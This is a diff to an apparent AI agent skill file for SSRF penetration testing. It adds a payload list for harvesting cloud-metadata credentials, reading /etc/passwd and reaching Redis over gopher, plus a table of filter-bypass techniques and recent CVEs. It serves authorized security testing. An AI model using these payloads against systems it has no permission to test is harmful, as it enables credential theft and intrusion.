@@ -1,7 +1,7 @@
 ---
 name: godmode-ssrf
 description: "Server-side request forgery for authorized web and API testing: detect and exploit full-read, blind, and semi-blind SSRF to reach internal services and cloud metadata. Covers cloud IMDS looting (AWS IMDSv1 and IMDSv2 token dance, GCP, Azure, DigitalOcean, Alibaba), allowlist/denylist bypass (IP encoding, decimal/octal/IPv6, DNS rebinding, redirect chains, URL-parser confusion), alternative schemes (gopher, file, dict, ftp, ldap), blind SSRF via OAST, and SSRF→RCE pivots (Redis/gopher, internal admin panels, unauth internal APIs). Load when any user-controllable value becomes a server-side request — URLs, webhooks, PDF/SVG/image fetchers, file imports, link previews, XML/SAML parsers, or API callbacks."
-version: "1.0.0"
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / API / Cloud workload"
@@ -86,6 +86,24 @@ sources:
     url: "https://www.csoonline.com/article/3959148/hackers-attempted-to-steal-aws-credentials-using-ssrf-flaws-within-hosted-sites.html"
     date: "2025-03"
     kind: blog
+  - title: "Truffle Security — Bypassing SSRF protections to reach cloud metadata (3 IMDSv2 bypass techniques)"
+    url: "https://trufflesecurity.com/research/vulnerability-research/bypassing-ssrf-protections-cloud-metadata"
+    date: "2025"
+    kind: research
+  - title: "Intigriti — Exploiting PDF generators: finding SSRF in PDF generators"
+    url: "https://intigriti.com/researchers/blog/hacking-tools/exploiting-pdf-generators-a-complete-guide-to-finding-ssrf-vulnerabilities-in-pdf-generators"
+    kind: research
+  - title: "VulnCheck — Monsta FTP SSRF IPv6 blocklist bypass"
+    url: "https://www.vulncheck.com/blog/monsta-ftp-ssrf-ipv6-blocklist-bypass"
+    kind: research
+  - title: "Miggo / NVD — CVE-2026-27127 (Craft CMS DNS-rebinding bypass of CVE-2025-68437 SSRF fix)"
+    url: "https://www.miggo.io/vulnerability-database/cve/CVE-2026-27127"
+    date: "2026-02"
+    kind: cve
+  - title: "DEF CON 27 — Ben Sadeghipour & Cody Brocious: Owning the Clout through SSRF and PDF generators"
+    url: "https://www.slideshare.net/slideshow/def-con-27-ben-sadeghipour-owning-the-clout-through-ssrf-and-pdf-generators/231811007"
+    date: "2019-08"
+    kind: talk
   - title: "HackTricks — SSRF (Server Side Request Forgery)"
     url: "https://book.hacktricks.xyz/pentesting-web/ssrf-server-side-request-forgery"
     kind: research
@@ -241,6 +259,45 @@ Common chains: gopher→**Redis** (write webshell to web root, inject SSH key, o
 
 ---
 
+## Payload Arsenal
+
+High-signal selection below. The **exhaustive set** — the full AWS/GCP/Azure/OCI/DO/Alibaba/Kubernetes metadata dances, every IP-encoding and parser-confusion variant, all schemes (gopher/dict/file/ftp/ldap/tftp), DNS-rebinding recipes, PDF/headless-Chrome/SVG sink payloads, and gopher protocol strings for Redis/FastCGI/SMTP/memcached/MySQL — is in [`arsenal.md`](arsenal.md). Classify the channel (full-read / semi-blind / blind) and confirm the client's behaviour (from the OAST `User-Agent`) before choosing.
+
+```text
+# 1. CONFIRM outbound control (works even when the response is hidden)
+http://<id>.oast.site/            http://<id>.oast.site:80/       # DNS + HTTP = SSRF
+
+# 2. INTERNAL pivot
+http://127.0.0.1/   http://localhost/   http://[::1]/   http://127.0.0.1:6379/
+
+# 3. AWS metadata — IMDSv1 (instant creds if reachable)
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/<ROLE>
+http://169.254.169.254/latest/user-data
+# AWS IMDSv2 token dance (needs method + header control, or gopher)
+PUT http://169.254.169.254/latest/api/token   -H 'X-aws-ec2-metadata-token-ttl-seconds: 21600'
+GET http://169.254.169.254/latest/meta-data/… -H 'X-aws-ec2-metadata-token: <token>'
+
+# 3b. GCP (header required) / Azure (header required)
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+  -H 'Metadata-Flavor: Google'
+http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/
+  -H 'Metadata: true'
+# other clouds
+http://169.254.169.254/metadata/v1/            # DigitalOcean
+http://100.100.100.100/latest/meta-data/       # Alibaba
+
+# 4. FILTER BYPASS (encodings of 127.0.0.1 / 169.254.169.254)
+http://127.1/   http://0/   http://2130706433/   http://0x7f000001/   http://0177.0.0.1/
+http://127.0.0.1.nip.io/   http://[::ffff:169.254.169.254]/   http://a@169.254.169.254/
+http://169.254.169.254#@expected-host.com/      http://2852039166/   (169.254.169.254 decimal)
+
+# 5. SCHEMES → beyond HTTP
+file:///etc/passwd      dict://127.0.0.1:6379/info      gopher://127.0.0.1:6379/_<RESP bytes>
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Keep dated and sourced; verify versions against vendor advisories before reporting.
@@ -250,21 +307,34 @@ Keep dated and sourced; verify versions against vendor advisories before reporti
 | 2024-05 | **CVE-2024-29415 — non-standard IP representation bypass** | apps using node `ip` package `isPublic()`/`isPrivate()` | Octal/decimal/mixed reps misclassified as public → SSRF filter bypass — NVD |
 | 2024-01 | **CVE-2024-0455 — SSRF → EC2 credential theft** | AnythingLLM web scraper | Reaches `169.254.169.254`; fix drops traffic to IMDS via iptables — vendor |
 | 2025-09 | **CVE-2025-51591 — SSRF via iframe to IMDS/private resources** | Pandoc (HTML→ conversion) | Document converter fetches attacker URLs incl. metadata — vendor advisory |
-| 2026-02 | **GHSA-gp2f-7wcm-5fhx — DNS rebinding bypass of SSRF fix** | Craft CMS (bypass of CVE-2025-68437 fix) | Validation and fetch do separate DNS lookups; pin the IP — OSV |
+| 2026-02 | **GHSA-gp2f-7wcm-5fhx / CVE-2026-27127 — DNS rebinding bypass of SSRF fix** | Craft CMS (bypass of the CVE-2025-68437 fix; CVSS ~7.0) | Validation and fetch do separate DNS lookups; the fix only covered IPv6 — rebinding reaches all blocked IPs; pin the IP — OSV / Miggo |
+| 2025 | **Spray&Pray4Bind — DNS rebinding against modern caching defenses** (Azure CVE-2025-29972) | Azure Storage Resource Provider SSRF (CVSS 9.9); technique generalizes | Novel rebinding that defeats resolver caching to win the validate→fetch race; chained SSRFs for tenant compromise — con talk |
+| 2025 | **3 IMDSv2 bypass techniques against common web frameworks** | Apps where IMDSv2 is *improperly configured* (hop limit, proxying) | Reach EC2 metadata despite IMDSv2 when the token/header path is mishandled — Truffle Security |
+| 2025 | **Monsta FTP — IPv6-mapped blocklist bypass** | SSRF denylists that only model IPv4 | IPv4-mapped IPv6 (`::ffff:169.254.169.254`) slips the blocklist; fix added a post-connect recheck — VulnCheck |
+| 2025-09 | **CVE-2025-51591 — SSRF via iframe to IMDS/private resources** | Pandoc (HTML→ conversion) | Document converter fetches attacker URLs incl. metadata — vendor advisory |
+| 2026 | **Budibase (CVE-2026-54353) — DNS-pinning fix silently bypassed on the REST path** | Budibase REST datasource | Pinning defeated on the most-used outbound path; rebinding still reaches metadata — advisory |
+| ongoing | **PDF / headless-Chrome / SVG renderers as SSRF sinks** | wkhtmltopdf, HeadlessChrome, Gotenberg (GHSA-chwh-f6gm-r836 redirect deny-list bypass), ImageMagick/SVG | User HTML/SVG rendered server-side fetches internal/loopback; redirect-based deny-list bypass — Intigriti / DEF CON 27 / advisories |
 | 2025-03 | **In-the-wild IMDS credential harvesting via app SSRF** | AWS EC2 workloads on IMDSv1 | Multi-day campaign hitting `169.254.169.254` through site SSRF — F5 Labs / CSO |
 | ongoing | **Blind SSRF → RCE via gopher/Redis** | internal Redis/FastCGI reachable from the app | Gopherus/SSRFmap craft raw protocol bytes — Assetnote / tool docs |
 
-Prefer citing the vendor advisory for any CVE-specific claim; do not invent CVE numbers.
+Prefer citing the vendor advisory for any CVE-specific claim; do not invent CVE numbers. CVE mappings for the Craft CMS rebinding bypass differ across trackers (GHSA-gp2f-7wcm-5fhx vs CVE-2026-27127) — confirm against NVD before reporting.
 
 ---
 
-## WAF / Filter / Defense Bypass
+## Bypass Playbook
 
-- **Parser confusion:** `@`, `#`, `\`, `%2f`, backslash-host, and credential-in-URL tricks split what the validator sees from what the HTTP client dials.
-- **Resolver tricks:** DNS rebinding (above), attacker-controlled A records to internal IPs, `nip.io`/`sslip.io` wildcard DNS.
-- **Encoding:** decimal/octal/hex IPs, IPv6 shorthand and IPv4-mapped IPv6, mixed encodings, double URL-encoding.
-- **Scheme downgrade/upgrade:** 30x redirect from `https://` to `gopher://`/`file://`; case variation (`GopHer://`).
-- Match each bypass to the observed behavior of the specific client/library (from the OAST `User-Agent`) rather than spraying. Full set in `godmode-waf-bypass`.
+Each bypass is tied to the defense it defeats. The **full playbook** — every IP-encoding table, parser-confusion matrix, DNS-rebinding recipes (incl. caching-defeating variants), redirect chains, scheme tricks, and IPv6/mapped-address bypasses — is in [`bypasses.md`](bypasses.md). Match each to the observed client/library (from the OAST `User-Agent`) rather than spraying. Cross-surface WAF evasion lives in `godmode-waf-bypass`.
+
+| Defense in place | Bypass class |
+|---|---|
+| Denylist of `127.*`/`169.254.*`/RFC1918 (string match) | alt IP encodings (decimal/octal/hex/IPv6), short forms (`127.1`, `0`), `nip.io`/`sslip.io` |
+| Denylist that only models IPv4 | IPv4-mapped IPv6 `[::ffff:169.254.169.254]`, `[::1]`, IPv6 shorthand (Monsta FTP class) |
+| URL-parser validates host, client dials differently | credential-in-URL `a@169.254.169.254`, `#`/`\`/`%2f` confusion, parser desync |
+| Resolve-then-validate (no IP pin) | **DNS rebinding** (0-TTL / rotating A records); caching-defeat variants (Spray&Pray4Bind) |
+| http(s)-only allowlist, follows redirects | redirector returns `302 Location: http://169.254.169.254/…` or `gopher://` |
+| GET-only SSRF vs **IMDSv2** | header/method control, gopher raw request, or misconfigured hop-limit/proxy (Truffle 2025) |
+| Scheme blocklist | case variation (`GopHer://`), redirect downgrade to `gopher:`/`file:` |
+| Allowlist of a trusted domain | open-redirect on the allowlisted host → chains to internal |
 
 ---
 
@@ -324,5 +394,9 @@ python3 gopherus.py --exploit redis     python3 ssrfmap.py -r req.txt -p url -m 
 - AWS — IMDSv2 docs — https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/configuring-instance-metadata-service.html
 - Assetnote — Blind SSRF chains — https://blog.assetnote.io/2021/01/13/blind-ssrf-chains/
 - Gopherus / SSRFmap — gopher & automated SSRF exploitation — https://github.com/tarunkant/Gopherus
-- CVEs — CVE-2024-29415, CVE-2024-0455, CVE-2025-51591, GHSA-gp2f-7wcm-5fhx — see NVD/OSV
+- Truffle Security — Bypassing SSRF protections to reach cloud metadata (3 IMDSv2 bypasses, 2025)
+- Intigriti — Exploiting PDF generators (SSRF); DEF CON 27 — Owning the Clout through SSRF & PDF generators
+- VulnCheck — Monsta FTP SSRF IPv6 blocklist bypass
+- CVEs — CVE-2024-29415, CVE-2024-0455, CVE-2025-51591, CVE-2025-29972 (Azure), CVE-2026-27127 / GHSA-gp2f-7wcm-5fhx (Craft CMS), CVE-2026-54353 (Budibase) — see NVD/OSV
+- Companion files in this skill folder: `arsenal.md` (full metadata dances + schemes + gopher strings), `bypasses.md` (full filter/rebinding/redirect bypasses)
 - HackTricks — SSRF — https://book.hacktricks.xyz/pentesting-web/ssrf-server-side-request-forgery
